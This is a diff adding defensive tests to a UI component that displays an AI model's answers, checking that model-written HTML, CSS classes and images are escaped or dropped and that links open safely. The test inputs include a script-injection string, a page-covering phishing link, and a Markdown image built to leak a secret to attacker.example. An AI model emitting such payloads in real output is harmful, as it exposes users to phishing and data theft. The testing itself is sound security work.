@@ -64,8 +64,40 @@ describe('CMessagingAssistantCard', () => {
     expect(answer.find('strong').text()).toBe('open')
     expect(answer.findAll('li')).toHaveLength(2)
     expect(answer.find('script').exists()).toBe(false)
+    expect(answer.text()).toContain('<script>alert(1)</script>')
     // an answer with no steps has no fold to open
     expect(w.find('[data-testid="messaging-assistant-summary"]').exists()).toBe(false)
+  })
+
+  // TL;DR: HTML, classes and pictures the model writes are not drawn; its
+  // links still open, in a new tab.
+  // Example: a link styled to cover the page shows as text, an image that
+  // would report to another site is not fetched, a Markdown link opens with
+  // no opener, referrer or endorsement.
+  it('draws no HTML, class or picture the model wrote, and opens its links in a new tab', () => {
+    const model =
+      'Sure: <a class="fixed inset-0 z-50 block" href="https://phish.example/login">Session expired</a> ' +
+      '![x](https://attacker.example/p.png?d=secret) and [the docs](https://docs.example/a)'
+    // the server keeps the model's text escaped in a paragraph
+    const escaped = model
+      .replace(/&/g, '&amp;')
+      .replace(/</g, '&lt;')
+      .replace(/>/g, '&gt;')
+      .replace(/"/g, '&#34;')
+    const w = render({ status: 'done' }, `<p>${escaped}</p><p>- [ ] a task</p>`)
+    const answer = w.find('[data-testid="messaging-assistant-answer"]')
+    expect(answer.text()).toContain('<a class="fixed inset-0 z-50 block"')
+    expect(answer.find('img').exists()).toBe(false)
+    expect(answer.find('[class]').exists()).toBe(false)
+    const links = answer.findAll('a')
+    expect(links.map(a => a.text())).not.toContain('Session expired')
+    expect(links.find(a => a.text() === 'the docs')?.attributes('href')).toBe(
+      'https://docs.example/a',
+    )
+    for (const a of links) {
+      expect(a.attributes('target')).toBe('_blank')
+      expect(a.attributes('rel')).toBe('noopener noreferrer nofollow')
+    }
   })
 
   it('keeps Markdown whole through the stored message', () => {
@@ -73,9 +105,29 @@ describe('CMessagingAssistantCard', () => {
     expect(htmlToText(textToHTML(markdown))).toBe(markdown)
   })
 
+  // TL;DR: an ask refused because too many wait, or the person asked too
+  // often, says so; a reason the card does not know reads as a plain failure.
+  it('says an ask was refused for being busy, and any unknown reason as a failure', () => {
+    const busy = render({ status: 'failed', reason: 'busy' })
+    expect(busy.find('[data-testid="messaging-assistant-failed"]').text()).toBe(
+      'messaging.assistant.reasons.busy',
+    )
+    const unknown = render({ status: 'failed', reason: 'something-new' })
+    expect(unknown.find('[data-testid="messaging-assistant-failed"]').text()).toBe(
+      'messaging.assistant.reasons.failed',
+    )
+  })
+
   // TL;DR: a run that failed says why, and shows no answer.
   it('says why a failed run has no answer', () => {
-    for (const reason of ['failed', 'denied', 'unavailable', 'interrupted', 'something-new']) {
+    for (const reason of [
+      'failed',
+      'denied',
+      'unavailable',
+      'interrupted',
+      'busy',
+      'something-new',
+    ]) {
       const w = render({ status: 'failed', reason })
       expect(w.find('[data-testid="messaging-assistant-failed"]').text()).not.toBe('')
       expect(w.find('[data-testid="messaging-assistant-answer"]').exists()).toBe(false)
